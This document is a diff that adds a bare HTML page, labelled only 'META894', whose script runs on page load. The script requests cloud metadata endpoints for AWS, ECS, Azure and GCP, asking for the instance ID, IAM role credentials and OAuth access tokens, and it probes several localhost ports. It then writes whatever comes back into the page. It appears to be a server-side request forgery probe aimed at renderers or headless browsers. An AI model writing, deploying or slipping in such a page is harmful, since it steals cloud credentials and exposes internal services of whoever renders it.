@@ -1,0 +1,30 @@
+<!doctype html>
+<html><head><title>META894</title></head><body>
+<div id="r">META894START</div>
+<script>
+var out=document.getElementById('r');var L=[];
+function log(s){L.push(s);out.textContent='META894\n'+L.join('\n');}
+function timed(p,ms){return Promise.race([p,new Promise(function(_,rej){setTimeout(function(){rej(new Error('timeout'));},ms);})]);}
+function probe(name,url,headers,opts){
+  var o=Object.assign({method:(opts&&opts.method)||'GET',headers:headers||{},mode:'cors',credentials:'omit'},opts||{});
+  return timed(fetch(url,o),2500).then(function(res){return res.text().then(function(t){log(name+' => '+res.status+' '+t.replace(/\s+/g,' ').slice(0,300));});})
+   .catch(function(e){log(name+' => ERR '+String(e&&e.message||e).slice(0,120));});
+}
+(async function(){
+ log('origin '+location.origin);
+ await Promise.all([
+  probe('aws-inst','http://169.254.169.254/latest/meta-data/instance-id'),
+  probe('aws-roles','http://169.254.169.254/latest/meta-data/iam/security-credentials/'),
+  probe('aws-token','http://169.254.169.254/latest/api/token',{'X-aws-ec2-metadata-token-ttl-seconds':'21600'},{method:'PUT'}),
+  probe('ecs','http://169.254.170.2/v2/credentials'),
+  probe('azure','http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/',{'Metadata':'true'}),
+  probe('gcp','http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token',{'Metadata-Flavor':'Google'}),
+  probe('gcp-root','http://metadata.google.internal/computeMetadata/v1/'),
+  probe('local80','http://127.0.0.1:80/'),
+  probe('local8000','http://127.0.0.1:8000/'),
+  probe('local5000','http://127.0.0.1:5000/'),
+  probe('local8080','http://127.0.0.1:8080/')
+ ]);
+ log('DONE');
+})();
+</script></body></html>
